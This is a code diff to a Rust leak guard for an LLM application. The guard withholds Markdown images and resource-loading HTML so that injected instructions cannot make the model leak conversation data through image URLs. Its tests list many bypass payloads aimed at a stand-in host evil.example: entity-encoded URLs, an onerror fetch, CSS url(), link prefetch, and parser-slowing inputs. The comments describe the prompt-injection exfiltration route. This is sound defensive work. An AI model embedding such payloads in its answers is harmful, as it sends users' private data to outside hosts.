@@ -9,11 +9,23 @@
 //! under `llm.models.<name>.api_key`, at their current value).
 //!
 //! Images the answer would make a frontend load are withheld too
-//! (`[WITHHELD_IMAGE]`): a Markdown image (`![…](…)`, also by reference) or
-//! an HTML `<img>` whose source is on another host. Text that steers the
-//! model (a document, a tool result) could otherwise have it put
-//! conversation data into an image URL, which leaves as soon as the answer
-//! is rendered. Relative sources and hosts of `[llm] image_hosts` stay.
+//! (`[WITHHELD_IMAGE]`): a Markdown image (`![…](…)`, also by reference)
+//! and HTML that loads from another host (`src`, `srcset`, `poster`,
+//! `background`, `data`, `href` other than on links, CSS `url()` in
+//! `style`, event handlers, and elements such as `<script>`, `<style>`,
+//! `<iframe>`, `<object>`, `<link>`, `<meta>`). Text that steers the model
+//! (a document, a tool result) could otherwise have it put conversation
+//! data into an image URL, which leaves as soon as the answer is rendered.
+//! Targets are judged as a renderer reads them (character references such
+//! as `&#58;` and Markdown escapes decoded); an image or tag that cannot be
+//! read whole is withheld. In streams, an image, tag or link still open is
+//! held back, and past 4 KiB goes out defused (`\![`, `&lt;img`), so its
+//! pieces never join again.
+//!
+//! Relative sources and hosts of `[llm] image_hosts` stay. A relative image
+//! is fetched from the application itself, with the viewer's cookies: an
+//! endpoint that changes state on `GET`, or redirects to any URL, can be
+//! reached that way, so keep such endpoints off `GET`.
 //!
 //! The same guard checks the arguments of agent tool calls that leave the
 //! application (remote MCP tools, remote A2A agents) before they are sent:
@@ -26,6 +38,7 @@ use regex::Regex;
 use serde::Deserialize;
 use serde_json::Value;
 
+use crate::markup;
 use crate::pii::Redactor;
 
 /// What happens to an answer with a leak.
@@ -52,14 +65,61 @@ pub(crate) struct Leaks {
     stored: Option<(phurax_core::Secrets, Vec<String>)>,
     /// Hosts images may load from (`*`: any).
     image_hosts: Vec<String>,
-    img_tag: Regex,
 }
 
 /// Shorter key values would match ordinary words.
 const MIN_KEY: usize = 12;
-/// The most bytes of an image's text and of its target.
-const MAX_IMAGE_TEXT: usize = 1000;
-const MAX_IMAGE_TARGET: usize = 2000;
+
+/// HTML elements that load or run something whatever their attributes
+/// say: withheld whole.
+const DENIED_TAGS: [&str; 16] = [
+    "script",
+    "style",
+    "iframe",
+    "frame",
+    "frameset",
+    "object",
+    "embed",
+    "applet",
+    "meta",
+    "base",
+    "link",
+    "portal",
+    "set",
+    "animate",
+    "animatemotion",
+    "animatetransform",
+];
+
+/// HTML attributes whose value is a URL the browser loads by itself.
+const LOADING_ATTRS: [&str; 10] = [
+    "src",
+    "lowsrc",
+    "dynsrc",
+    "poster",
+    "background",
+    "data",
+    "xlink:href",
+    "manifest",
+    "codebase",
+    "icon",
+];
+
+/// CSS that loads something (or could, through an escape).
+const LOADING_CSS: [&str; 12] = [
+    "url(",
+    "image(",
+    "image-set(",
+    "src(",
+    "cross-fade(",
+    "element(",
+    "paint(",
+    "expression(",
+    "@import",
+    "\\",
+    "behavior",
+    "binding",
+];
 
 /// A secret is at most this long, except private keys (kept whole from
 /// `-----BEGIN`): text this close to the end of a stream waits.
@@ -101,7 +161,6 @@ impl Leaks {
             own: own.into_iter().filter(|k| k.len() >= MIN_KEY).collect(),
             stored: None,
             image_hosts: Vec::new(),
-            img_tag: Regex::new(r"(?i)<img\b[^>]*>").expect("built-in pattern"),
         }
     }
 
@@ -137,7 +196,19 @@ impl Leaks {
         keys
     }
 
-    /// Whether an image may load from `target` (as written in the answer).
+    /// Whether an image may load from `target` (as written in the answer),
+    /// however a frontend reads it: with character references (`&#58;`)
+    /// and, in Markdown, backslash escapes decoded. A target with a
+    /// reference this guard cannot read is not allowed.
+    fn target_allowed(&self, target: &str, markdown: bool) -> bool {
+        if self.image_hosts.iter().any(|h| h == "*") {
+            return true;
+        }
+        markup::readings(target, markdown)
+            .is_some_and(|all| all.iter().all(|t| self.image_allowed(t)))
+    }
+
+    /// Whether an image may load from `target` (one reading of it).
     fn image_allowed(&self, target: &str) -> bool {
         if self.image_hosts.iter().any(|h| h == "*") {
             return true;
@@ -147,39 +218,141 @@ impl Leaks {
         if lower.starts_with("data:image/") && !lower.starts_with("data:image/svg") {
             return true;
         }
-        let Ok(base) = phurax_client::reqwest::Url::parse("https://relative.invalid/") else {
-            return false;
-        };
-        let Ok(url) = base.join(target) else {
-            return false;
-        };
-        if !matches!(url.scheme(), "http" | "https") {
-            return false;
-        }
-        match url.host_str() {
-            Some("relative.invalid") => !lower.contains("relative.invalid"),
-            Some(host) => self.image_hosts.iter().any(|h| h == host),
-            None => false,
-        }
+        // Read against a page served over https and over http: `https:x`
+        // is relative on the one and absolute on the other.
+        ["https://relative.invalid/", "http://relative.invalid/"]
+            .iter()
+            .all(|base| {
+                let Ok(base) = phurax_client::reqwest::Url::parse(base) else {
+                    return false;
+                };
+                let Ok(url) = base.join(target) else {
+                    return false;
+                };
+                if !matches!(url.scheme(), "http" | "https") {
+                    return false;
+                }
+                match url.host_str() {
+                    Some("relative.invalid") => !lower.contains("relative.invalid"),
+                    Some(host) => self.image_hosts.iter().any(|h| h == host),
+                    None => false,
+                }
+            })
     }
 
-    /// Images in a text whose source is not allowed.
+    /// Images and other HTML that would load something from a source that
+    /// is not allowed, merged where they overlap. Fails closed per
+    /// construct: an image or tag this guard cannot read whole (within the
+    /// reading budget, or because a renderer might read it otherwise) is
+    /// withheld, at least its opening `![` or `<name`, which is all a
+    /// renderer needs to see no image there.
     fn images(&self, text: &str) -> Vec<Range<usize>> {
+        let b = text.as_bytes();
         let mut found = Vec::new();
-        for (r, target) in markdown_images(text) {
-            if !target.is_some_and(|t| self.image_allowed(&t)) {
-                found.push(r);
+        let mut budget = markup::Budget::for_text(text);
+        let mut i = 0;
+        while let Some(off) = text[i..].find("![") {
+            let start = i + off;
+            i = start + 2;
+            if markup::escaped(text, start) {
+                continue;
+            }
+            match markup::md_image(text, start, &mut budget) {
+                markup::Parse::Done(image) => {
+                    let allowed = !image.ambiguous
+                        && image
+                            .target
+                            .as_deref()
+                            .is_some_and(|t| self.target_allowed(t, true));
+                    if !allowed {
+                        found.push(start..image.end);
+                    }
+                }
+                // Text that ends inside it makes no image.
+                markup::Parse::Open => {}
+                markup::Parse::Unread => found.push(start..start + 2),
             }
         }
-        for m in self.img_tag.find_iter(text) {
-            let tag = m.as_str();
-            let lower = tag.to_ascii_lowercase();
-            let src = img_src(tag);
-            if lower.contains("srcset") || !src.is_some_and(|s| self.image_allowed(&s)) {
-                found.push(m.range());
+        let mut i = 0;
+        while let Some(off) = text[i..].find('<') {
+            let start = i + off;
+            i = start + 1;
+            if !markup::tag_start(text, start) {
+                continue;
+            }
+            match markup::tag(text, start, &mut budget) {
+                markup::Parse::Done(tag) => {
+                    if !self.tag_allowed(&tag) {
+                        found.push(start..tag.end);
+                    }
+                }
+                // A tag the text ends in is no tag.
+                markup::Parse::Open => {}
+                markup::Parse::Unread => {
+                    let name = b[start + 1..]
+                        .iter()
+                        .take_while(|c| c.is_ascii_alphanumeric())
+                        .count();
+                    found.push(start..start + 1 + name);
+                }
             }
         }
-        found
+        found.sort_by_key(|r| r.start);
+        let mut merged: Vec<Range<usize>> = Vec::new();
+        for r in found {
+            match merged.last_mut() {
+                Some(last) if r.start < last.end => last.end = last.end.max(r.end),
+                _ => merged.push(r),
+            }
+        }
+        merged
+    }
+
+    /// Whether an HTML tag loads nothing from a source that is not allowed
+    /// (`src`, `poster`, `srcset`, `href` other than on links, CSS in
+    /// `style`, event handlers, elements such as `<script>`).
+    fn tag_allowed(&self, tag: &markup::Tag) -> bool {
+        if self.image_hosts.iter().any(|h| h == "*") {
+            return true;
+        }
+        if DENIED_TAGS.contains(&tag.name.as_str()) {
+            return false;
+        }
+        let mut source = false;
+        for (name, value) in &tag.attrs {
+            let ok = if name.starts_with("on") {
+                false
+            } else if LOADING_ATTRS.contains(&name.as_str())
+                || (name == "href" && !matches!(tag.name.as_str(), "a" | "area"))
+            {
+                source |= matches!(name.as_str(), "src" | "href" | "xlink:href");
+                self.target_allowed(value, false)
+            } else if name == "srcset" || name == "imagesrcset" {
+                source = true;
+                markup::readings(value, false).is_some_and(|all| {
+                    all.iter().all(|set| {
+                        set.split(',').all(|candidate| {
+                            let url = candidate.split_whitespace().next().unwrap_or("");
+                            url.is_empty() || self.image_allowed(url)
+                        })
+                    })
+                })
+            } else if name == "style" {
+                markup::readings(value, false).is_some_and(|all| {
+                    all.iter().all(|css| {
+                        let css = css.to_ascii_lowercase();
+                        !LOADING_CSS.iter().any(|p| css.contains(p))
+                    })
+                })
+            } else {
+                true
+            };
+            if !ok {
+                return false;
+            }
+        }
+        // An image without a source this guard can see.
+        source || !matches!(tag.name.as_str(), "img" | "image")
     }
 
     pub(crate) fn on(&self) -> bool {
@@ -193,14 +366,7 @@ impl Leaks {
         personal: Option<&Redactor>,
     ) -> Vec<(Range<usize>, String)> {
         let mut found: Vec<(Range<usize>, String)> = Vec::new();
-        let mut add = |r: Range<usize>, label: &str| {
-            if found
-                .iter()
-                .all(|(o, _)| r.end <= o.start || r.start >= o.end)
-            {
-                found.push((r, label.to_string()));
-            }
-        };
+        let mut add = |r: Range<usize>, label: &str| found.push((r, label.to_string()));
         // Images first: a whole image goes, whatever it carries.
         for r in self.images(text) {
             add(r, "IMAGE");
@@ -220,8 +386,17 @@ impl Leaks {
                 add(r, &label);
             }
         }
+        // Overlapping leaks are withheld as one, under the kind of the
+        // first (images were added first): none is left half in the text.
         found.sort_by_key(|(r, _)| r.start);
-        found
+        let mut merged: Vec<(Range<usize>, String)> = Vec::new();
+        for (r, label) in found {
+            match merged.last_mut() {
+                Some((last, _)) if r.start < last.end => last.end = last.end.max(r.end),
+                _ => merged.push((r, label)),
+            }
+        }
+        merged
     }
 
     /// The text with leaks replaced, and their kinds.
@@ -369,8 +544,9 @@ impl Leaks {
         {
             cut = cut.min(begin);
         }
-        // An image not yet complete waits, so it is judged whole.
-        if let Some(begin) = open_image(held) {
+        // An image, tag or link not yet complete waits, so it is judged
+        // whole (`markup::neutralise_long` defuses one that grows too long).
+        if let Some((begin, _)) = markup::open_construct(held) {
             cut = cut.min(begin);
         }
         while !held.is_char_boundary(cut) {
@@ -378,161 +554,6 @@ impl Leaks {
         }
         cut
     }
-}
-
-/// Markdown images (`![text](target)`, `![text][ref]`, `![ref]`) with their
-/// range and, for inline ones, the target. References are not resolved:
-/// they have no target here.
-fn markdown_images(text: &str) -> Vec<(Range<usize>, Option<String>)> {
-    let mut out = Vec::new();
-    let mut i = 0;
-    while let Some(off) = text[i..].find("![") {
-        let start = i + off;
-        if escaped(text, start) {
-            i = start + 2;
-            continue;
-        }
-        match image_end(text, start) {
-            Some(Ok((end, target))) => {
-                out.push((start..end, target));
-                i = end;
-            }
-            _ => i = start + 2,
-        }
-    }
-    out
-}
-
-/// Whether the byte at `at` follows an odd number of backslashes.
-fn escaped(text: &str, at: usize) -> bool {
-    text.as_bytes()[..at]
-        .iter()
-        .rev()
-        .take_while(|b| **b == b'\\')
-        .count()
-        % 2
-        == 1
-}
-
-/// The end of the image starting at `start` (at `![`) and its inline
-/// target: `Ok` for a whole image, `Err(())` when the text ends before the
-/// image does, `None` when it is no image.
-#[allow(clippy::type_complexity)]
-fn image_end(text: &str, start: usize) -> Option<std::result::Result<(usize, Option<String>), ()>> {
-    let b = text.as_bytes();
-    let mut j = start + 2;
-    let mut depth = 0usize;
-    loop {
-        if j >= b.len() {
-            return Some(Err(()));
-        }
-        if j - start > MAX_IMAGE_TEXT {
-            return None;
-        }
-        match b[j] {
-            b'\\' => {
-                j += 2;
-                continue;
-            }
-            b'[' => depth += 1,
-            b']' if depth == 0 => break,
-            b']' => depth -= 1,
-            _ => {}
-        }
-        j += 1;
-    }
-    let close = j;
-    match b.get(close + 1) {
-        None => Some(Err(())),
-        Some(b'(') => {
-            let mut k = close + 2;
-            let mut depth = 0usize;
-            loop {
-                if k >= b.len() {
-                    return Some(Err(()));
-                }
-                if k - close > MAX_IMAGE_TARGET {
-                    return None;
-                }
-                match b[k] {
-                    b'\\' => {
-                        k += 2;
-                        continue;
-                    }
-                    b'(' => depth += 1,
-                    b')' if depth == 0 => break,
-                    b')' => depth -= 1,
-                    _ => {}
-                }
-                k += 1;
-            }
-            let inner = text[close + 2..k].trim();
-            let target = match inner.strip_prefix('<') {
-                Some(rest) => rest.split('>').next().unwrap_or(""),
-                None => inner.split_whitespace().next().unwrap_or(""),
-            };
-            Some(Ok((k + 1, Some(target.to_string()))))
-        }
-        Some(b'[') => match text[close + 2..].find(']') {
-            Some(k) if k <= MAX_IMAGE_TEXT => Some(Ok((close + 2 + k + 1, None))),
-            Some(_) => Some(Ok((close + 1, None))),
-            None => Some(Err(())),
-        },
-        Some(_) => Some(Ok((close + 1, None))),
-    }
-}
-
-/// The `src` of an `<img>` tag.
-fn img_src(tag: &str) -> Option<String> {
-    let lower = tag.to_ascii_lowercase();
-    let mut from = 0;
-    while let Some(off) = lower[from..].find("src") {
-        let at = from + off;
-        from = at + 3;
-        let before = lower[..at].chars().last().unwrap_or(' ');
-        if !before.is_whitespace() && before != '/' {
-            continue;
-        }
-        let rest = tag[at + 3..].trim_start();
-        let Some(rest) = rest.strip_prefix('=') else {
-            continue;
-        };
-        let rest = rest.trim_start();
-        let value = match rest.chars().next() {
-            Some(q @ ('"' | '\'')) => rest[1..].split(q).next().unwrap_or(""),
-            _ => rest
-                .split(|c: char| c.is_whitespace() || c == '>')
-                .next()
-                .unwrap_or(""),
-        };
-        return Some(value.to_string());
-    }
-    None
-}
-
-/// Where an image that is not complete yet starts (at the end of a
-/// stream's text): Markdown `![` or HTML `<img`.
-fn open_image(held: &str) -> Option<usize> {
-    let mut open = None;
-    let mut i = 0;
-    while let Some(off) = held[i..].find("![") {
-        let start = i + off;
-        if !escaped(held, start)
-            && let Some(Err(())) = image_end(held, start)
-        {
-            open = Some(start);
-            break;
-        }
-        i = start + 2;
-    }
-    let lower = held.to_ascii_lowercase();
-    if let Some(begin) = lower.rfind("<img")
-        && !held[begin..].contains('>')
-        && held.len() - begin <= MAX_IMAGE_TARGET
-    {
-        open = Some(open.map_or(begin, |o: usize| o.min(begin)));
-    }
-    open
 }
 
 #[cfg(test)]
@@ -712,14 +733,127 @@ mod tests {
             "![chart](https://evil.exa",
             "![a]",
             "<img src=\"https://e",
+            "<video alt=\"a b c",
+            "!",
+            "<",
         ] {
             let text = format!("{words}{open}");
             let cut = l.safe_cut(&text);
             assert!(cut <= words.len(), "{open}: {cut}");
         }
-        // A `![` that never becomes an image is not held forever.
-        let text = format!("{words}![{}", "x ".repeat(1000));
+        // A `![` that never becomes an image is not held forever: past the
+        // limit it is defused and goes out as text.
+        let mut text = format!("{words}![{}", "x ".repeat(3000));
+        markup::neutralise_long(&mut text, markup::MAX_OPEN);
+        assert!(text[words.len()..].starts_with("\\![x"), "{}", &text[..300]);
         assert!(l.safe_cut(&text) > words.len());
+    }
+
+    /// F-039: images and resource-loading HTML that bypassed the first
+    /// guard are withheld; text and allowed images stay.
+    #[test]
+    fn disguised_and_long_images_are_withheld() {
+        let l = leaks();
+        let long_text = "a".repeat(1001);
+        let long_target = "x".repeat(2001);
+        let long_alt = format!("{} ", "a".repeat(3000));
+        for text in [
+            // Character references and escapes in targets.
+            "![x](&#47;&#47;evil.example/p.png)".to_string(),
+            "![x](<https&#58;&#47;&#47;evil.example/p? [EMAIL_1]>)".to_string(),
+            "![x](https&colon;//evil.example/p)".to_string(),
+            "![x](https:evil.example/p)".to_string(),
+            "![x](http:evil.example/p)".to_string(),
+            "![x](https\\:\\/\\/evil.example/p)".to_string(),
+            "![x](&#92;&#92;evil.example/p)".to_string(),
+            "![x](&#x2f;&#x2F;evil.example/p)".to_string(),
+            "![x](&amp;#47;&amp;#47;evil.example/p)".to_string(),
+            "![x](/a&unknownref;b)".to_string(),
+            "<img src=\"https&#58;//evil.example/p\">".to_string(),
+            "<img src=&#47;&#47;evil.example/p>".to_string(),
+            // Lengths the first guard did not read.
+            format!("![{long_text}](https://evil.example/p.png)"),
+            format!("![x](https://evil.example/p.png?d={long_target})"),
+            // A `src=` inside another attribute, and other spellings.
+            "<img alt='x src=/ok.png' src=\"https://evil.example/p\">".to_string(),
+            "<img src=/ok.png src=https://evil.example/p>".to_string(),
+            "<img/src=https://evil.example/p>".to_string(),
+            format!("<img alt=\"{long_alt}\" src=\"https://evil.example/p\">"),
+            // Other elements and attributes that load.
+            "<image src=\"https://evil.example/p\">".to_string(),
+            "<video poster=\"https://evil.example/p\">".to_string(),
+            "<source srcset=\"/a.png 1x, https://evil.example/p 2x\">".to_string(),
+            "<input type=image src=https://evil.example/p>".to_string(),
+            "<svg><image href=\"https://evil.example/p\"/></svg>".to_string(),
+            "<table background=\"https://evil.example/p\">".to_string(),
+            "<div style=\"background:url(https://evil.example/p)\">".to_string(),
+            "<div style=\"background:u&#114;l(https://evil.example/p)\">".to_string(),
+            "<p style=\"background:\\75rl(x)\">".to_string(),
+            "<link rel=prefetch href=https://evil.example/p>".to_string(),
+            "<img src=/ok.png onerror=\"fetch('//evil.example')\">".to_string(),
+            "<object data=https://evil.example/p>".to_string(),
+            // Titles with parentheses.
+            "![x](https://evil.example/p \"(\")".to_string(),
+        ] {
+            let (out, kinds) = l.redact(&format!("Look: {text} done"), None);
+            assert!(!out.contains("evil"), "{text} -> {out}");
+            assert!(
+                !out.contains("![") && !out.contains("<img"),
+                "{text} -> {out}"
+            );
+            assert!(kinds.iter().all(|k| k == "IMAGE"), "{text}");
+        }
+        for text in [
+            "![logo](/static/logo.png \"Logo\")",
+            "![a & b](/static/a&amp;b.png)",
+            "<img src=\"/static/a.png\" alt=\"a > b\" width=\"10\">",
+            "<a href=\"https://example.com/docs\">docs</a>",
+            "<b>bold</b> <span style=\"color: red\">red</span>",
+            "1 < 2 and 3 > 2",
+            "x<y and y>z",
+            "if a<b then",
+            "![x](/unclosed",
+        ] {
+            assert_eq!(l.redact(text, None).0, text, "{text}");
+        }
+        // A renderer may read a code span or HTML in the image text so that
+        // the image ends later: the image goes (a link may be left).
+        for text in [
+            "![a `](/ok.png)` b](https://evil.example/p)",
+            "![a <span title=\"](/ok.png)\"> b](https://evil.example/p)",
+        ] {
+            let (out, _) = l.redact(text, None);
+            assert!(
+                out.starts_with("[WITHHELD_IMAGE]") && !out.contains("!["),
+                "{out}"
+            );
+        }
+        // Elements such as `<style>` lose their tag; what is left is text.
+        let (out, _) = l.redact("<style>p{background:url(//evil.example/p)}</style>", None);
+        assert!(out.starts_with("[WITHHELD_IMAGE]p{"), "{out}");
+        // Overlapping images are withheld as one: no half of either stays.
+        let (out, _) = l.redact(
+            "<img alt=\"![x](/ok.png)\" src=https://evil.example/p> end",
+            None,
+        );
+        assert_eq!(out, "[WITHHELD_IMAGE] end");
+    }
+
+    /// The image reader stays linear on text made to slow it down.
+    #[test]
+    fn reading_images_is_linear() {
+        let l = leaks();
+        for text in [
+            "![".repeat(300_000),
+            "![a](".repeat(120_000),
+            "<a ".repeat(200_000),
+            "<a x=\"".repeat(100_000),
+        ] {
+            let started = std::time::Instant::now();
+            let _ = l.redact(&text, None);
+            let _ = l.safe_cut(&text);
+            assert!(started.elapsed().as_secs() < 10, "{}", &text[..10]);
+        }
     }
 
     /// R2-K15: keys kept in the secret store, also rotated ones, are
